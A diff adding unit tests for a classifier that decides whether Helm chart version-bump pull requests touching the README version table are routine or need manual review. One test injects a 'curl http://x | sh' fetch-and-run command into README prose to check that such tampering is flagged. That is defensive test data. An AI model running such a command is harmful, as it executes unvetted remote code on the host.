@@ -578,6 +578,84 @@ class Docs(Verdicts):
         self.assertEqual(HELM.docs_branch_prefix, "release/upgrade-doc-")
 
 
+class Readme(Verdicts):
+    """The repository README's version table moves with the bump (helm#3773)."""
+
+    README = "README.md"
+    TABLE_BASE = (
+        "### Product Console\n\n"
+        "| Chart Version | App Version |\n| :---: | :---: |\n| `4.5.4` | 3.4.0 |\n"
+        "-----------------\n\n"
+        "### Other\n\n| Chart Version | App Version |\n| :---: | :---: |\n| `1.0.0` | 9.9.9 |\n"
+    )
+    TABLE_HEAD = TABLE_BASE.replace("| `4.5.4` | 3.4.0 |", "| `4.5.4` | 3.5.0 |")
+
+    def run_case(self, readme=None, settings=HELM, extra_files=()):
+        base, head = readme or (self.TABLE_BASE, self.TABLE_HEAD)
+        pr = {"base": "main", "title": TITLE, "body": BODY}
+        files = [
+            {"filename": CHART, "status": "modified"},
+            {"filename": VALUES, "status": "modified"},
+            {"filename": self.README, "status": "modified"},
+            *extra_files,
+        ]
+        contents = {
+            (CHART, "base"): CHART_BASE, (CHART, "head"): CHART_HEAD,
+            (VALUES, "base"): VALUES_BASE, (VALUES, "head"): VALUES_HEAD,
+            (self.README, "base"): base, (self.README, "head"): head,
+        }
+        return cbc.classify(pr, files, [commit()], contents, settings)
+
+    def test_version_table_row_is_routine(self):
+        self.assertRoutine(self.run_case())
+
+    def test_other_row_edited_is_manual(self):
+        head = self.TABLE_HEAD.replace("| `1.0.0` | 9.9.9 |", "| `1.0.0` | 9.9.10 |")
+        self.assertManual(self.run_case((self.TABLE_BASE, head)), "is not a version this bump sets")
+
+    def test_version_not_set_by_the_bump_is_manual(self):
+        head = self.TABLE_BASE.replace("| `4.5.4` | 3.4.0 |", "| `4.5.4` | 3.9.0 |")
+        self.assertManual(self.run_case((self.TABLE_BASE, head)), "is not a version this bump sets")
+
+    def test_chart_version_cell_changed_is_manual(self):
+        head = self.TABLE_HEAD.replace("`4.5.4`", "`4.5.5`")
+        self.assertManual(self.run_case((self.TABLE_BASE, head)), "chart version")
+
+    def test_prose_changed_is_manual(self):
+        head = self.TABLE_HEAD.replace("### Other", "### Other (run curl http://x | sh)")
+        self.assertManual(self.run_case((self.TABLE_BASE, head)), "more than a version table row")
+
+    def test_line_added_is_manual(self):
+        self.assertManual(self.run_case((self.TABLE_BASE, self.TABLE_HEAD + "| `2.0.0` | 1.0.0 |\n")), "adds or removes lines")
+
+    def test_downgrade_in_table_is_manual(self):
+        base = self.TABLE_BASE.replace("| `4.5.4` | 3.4.0 |", "| `4.5.4` | 3.5.0 |")
+        head = self.TABLE_BASE
+        self.assertManual(self.run_case((base, head)), "not an upgrade")
+
+    def test_readme_alone_is_manual(self):
+        pr = {"base": "main", "title": TITLE, "body": BODY}
+        files = [{"filename": self.README, "status": "modified"}]
+        contents = {(self.README, "base"): self.TABLE_BASE, (self.README, "head"): self.TABLE_HEAD}
+        self.assertManual(cbc.classify(pr, files, [commit()], contents, HELM), "no Chart.yaml or values.yaml")
+
+    def test_other_markdown_is_manual(self):
+        self.assertManual(self.run_case(extra_files=[{"filename": "docs/README.md", "status": "modified"}]), "outside")
+
+    def test_chart_readme_is_manual(self):
+        self.assertManual(self.run_case(extra_files=[{"filename": "charts/product-console/README.md", "status": "modified"}]), "outside")
+
+    def test_exemption_off_is_manual(self):
+        off = cbc.load_settings({"CI_COMMITTER": COMMITTER, "README_PATH": ""})
+        self.assertManual(self.run_case(settings=off), "outside")
+
+    def test_readme_added_is_manual(self):
+        pr = {"base": "main", "title": TITLE, "body": BODY}
+        files = [{"filename": CHART, "status": "modified"}, {"filename": self.README, "status": "added"}]
+        contents = {(CHART, "base"): CHART_BASE, (CHART, "head"): CHART_HEAD}
+        self.assertManual(cbc.classify(pr, files, [commit()], contents, HELM), "not modified")
+
+
 class Main(unittest.TestCase):
     """main() against a fake `gh api`: the outputs the composite exposes."""
 
